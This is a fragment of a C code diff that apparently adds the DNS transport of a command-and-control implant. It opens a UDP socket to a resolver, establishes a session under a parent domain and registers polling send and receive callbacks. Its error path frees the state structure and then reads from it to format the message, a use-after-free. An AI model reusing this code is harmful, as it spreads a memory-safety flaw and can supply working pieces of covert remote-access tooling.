+                    0x00ffffffu;
+    if (d->session_id == 0) {
+      d->session_id = 0x0000beefu;
+    }
+  }
+  d->txid = (uint16_t)(sliver_now_ms() & 0xffff);
+  d->sock = sliver_udp_open(d->resolver_host, d->resolver_port);
+  if (d->sock == NULL) {
+    free(c);
+    free(d);
+    if (err != NULL && err_len != 0) {
+      (void)snprintf(err, err_len, "dns: cannot open UDP socket to %s:%u", d->resolver_host,
+                     (unsigned)d->resolver_port);
+    }
+    return -1;
+  }
+  sliver_socket_set_recv_timeout(d->sock, d->timeout_ms);
+  sliver_socket_set_send_timeout(d->sock, d->timeout_ms * 2);
+  LOG_DEBUG("dns: parent %s resolver %s:%u", d->parent, d->resolver_host,
+            (unsigned)d->resolver_port);
+
+  if (dns_establish(d) != 0) {
+    sliver_socket_close(d->sock);
+    free(c);
+    free(d);
+    if (err != NULL && err_len != 0) {
+      (void)snprintf(err, err_len, "dns: session establish failed");
+    }
+    return -1;
+  }
+  LOG_INFO("dns: session established (id %u)", (unsigned)d->session_id);
+
+  c->kind = SLIVER_CHANNEL_POLL;
+  c->describe = dns_describe;
+  c->send = dns_send_cb;
+  c->recv = dns_recv_cb;
+  c->poll = dns_poll_cb;
+  c->close = dns_close_cb;
+  c->state = d;
+  *out = c;
+  return 0;
 }
